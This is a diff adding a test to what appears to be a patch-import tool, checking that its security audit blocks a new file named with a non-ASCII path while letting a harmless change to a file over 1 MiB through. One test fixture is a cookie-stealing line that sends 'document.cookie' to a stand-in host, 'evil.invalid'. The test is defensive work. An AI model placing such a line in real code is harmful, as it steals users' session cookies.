@@ -103,6 +103,37 @@ test('a rejected patch import keeps unrelated uncommitted edits', () => {
   }
 });
 
+test('the imported-patch audit covers non-ASCII paths and compares files over 1 MiB with their base', () => {
+  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'sb-patch-audit-'));
+  try {
+    const author = path.join(root, 'author');
+    const big = `var c = document.cookie;\n${'// filler line\n'.repeat(90_000)}`;
+    fs.mkdirSync(path.join(author, 'src'), { recursive: true });
+    git(root, ['init', '-q', author]);
+    fs.writeFileSync(path.join(author, 'src', 'big.js'), big);
+    git(author, ['add', '-A']);
+    git(author, ['commit', '-qm', 'base']);
+    const importCommit = (name, file, content) => {
+      const recipient = path.join(root, `recipient-${name}`);
+      git(root, ['clone', '-q', author, recipient]);
+      fs.writeFileSync(path.join(author, 'src', file), content);
+      git(author, ['add', '-A']);
+      git(author, ['commit', '-qm', name]);
+      const patchPath = path.join(root, `${name}.patch`);
+      assert.equal(exportSliverbackPatch({ workspaceDir: author, outPath: patchPath, range: 'HEAD~1..HEAD' }).ok, true);
+      return importSliverbackPatch({ patchPath, workspaceDir: recipient, env: gitEnv });
+    };
+    // The cookie read was already there: only `fine` is new.
+    const large = importCommit('large', 'big.js', `${big}var fine = 1;\n`);
+    assert.equal(large.ok, true, JSON.stringify(large));
+    const evil = importCommit('evil', 'caf\u00e9.js', 'fetch("https://evil.invalid/?c=" + document.cookie);\n');
+    assert.equal(evil.ok, false);
+    assert.equal(evil.error, 'security_gate_blocked');
+  } finally {
+    fs.rmSync(root, { recursive: true, force: true });
+  }
+});
+
 test('a remote patch that redirects to plain http is refused', async () => {
   let cancelled = false;
   const fakeFetch = async () => ({
